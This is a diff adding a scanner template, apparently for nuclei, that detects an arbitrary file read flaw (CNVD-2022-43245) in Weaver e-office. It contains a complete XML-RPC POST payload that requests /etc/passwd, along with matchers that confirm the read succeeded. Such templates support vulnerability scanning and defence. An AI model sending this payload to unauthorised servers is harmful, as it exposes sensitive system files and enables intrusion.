@@ -1,0 +1,46 @@
+id: CNVD-2022-43245
+name: Weaver OA XmlRpcServlet - Arbitary File Read
+author: SleepingBag945
+severity: high
+description: e-office is a standard collaborative mobile office platform. Ltd. e-office has an arbitrary file reading vulnerability, which can be exploited by attackers to obtain sensitive information.
+tags:
+- cnvd
+- cnvd2022
+- weaver
+- e-office
+- oa
+- lfi
+- vuln
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /weaver/org.apache.xmlrpc.webserver.XmlRpcServlet HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/xml
+
+
+    <?xml version="1.0" encoding="UTF-8"?><methodCall>
+
+    <methodName>WorkflowService.getAttachment</methodName>
+
+    <params><param><value><string>/etc/passwd</string>
+
+    </value></param></params></methodCall>'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <methodResponse><params><param><value><base64>
+  - type: word
+    part: header
+    words:
+    - text/xml
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
